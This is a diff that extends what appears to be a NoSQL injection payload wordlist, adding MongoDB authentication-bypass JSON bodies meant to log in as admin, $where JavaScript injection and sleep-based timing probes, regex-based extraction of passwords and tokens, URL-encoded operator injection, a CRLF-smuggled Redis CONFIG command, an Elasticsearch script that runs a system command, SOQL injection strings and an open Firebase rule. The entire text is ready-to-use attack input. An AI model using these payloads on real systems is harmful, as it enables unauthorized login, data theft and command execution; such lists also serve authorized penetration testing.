@@ -293,3 +293,49 @@ username[$regex]=^admin&password[$ne]=1
 {"_id":{"$ne":null}}
 {"$or":[{},{"x":"y"}]}
 [$func]=function(){return true}
+
+# ── AUTH BYPASS (JSON body — login as any user) ──
+{"username": "admin", "password": {"$ne": "x"}}
+{"username": {"$in": ["admin","administrator","root"]}, "password": {"$ne": ""}}
+{"user": {"$regex": "^admin"}, "pass": {"$ne": 1}}
+{"email": {"$ne": ""}, "password": {"$regex": ".*"}}
+
+# ── $where JS INJECTION (MongoDB) ──
+{"$where": "this.password == this.password"}
+{"$where": "sleep(5000)"}
+{"$where": "function(){return true}"}
+{"$where": "this.username=='admin'"}
+{"$where": "return /.*/.test(this.password)"}
+
+# ── OPERATOR COMBOS / REGEX EXFIL ──
+{"password": {"$regex": "^a"}}
+{"password": {"$regex": "^admin$"}}
+{"password": {"$regex": "^.{8}$"}}
+{"token": {"$regex": "^0"}}
+{"$or": [{"a": 1}, {"b": 2}]}
+{"$and": [{"username": "admin"}, {"password": {"$ne": null}}]}
+{"$nor": [{"x": 1}]}
+
+# ── QUERY-STRING / URL-ENCODED FORM INJECTION ──
+username[$regex]=admin&password[$ne]=1
+user[$exists]=true&pass[$exists]=true
+id[$ne]=-1
+search[$regex]=.*
+
+# ── TYPE JUGGLING / ARRAY INJECTION ──
+{"id": [1,2,3]}
+{"username": ["admin"]}
+{"role": {"$type": 2}}
+{"active": {"$exists": true}}
+
+# ── COUCHDB / ELASTICSEARCH / REDIS ──
+{"selector": {"_id": {"$gt": null}}}
+{"query": {"bool": {"must": {"match_all": {}}}}}
+{"query": {"query_string": {"query": "*"}}}
+*/1\r\nCONFIG GET *\r\n
+{"script": {"source": "Runtime.getRuntime().exec('id')"}}
+
+# ── SOQL (Salesforce) / FIREBASE ──
+' OR Name != '
+1' AND 1=1 AND '1'='1
+{".read": true, ".write": true}
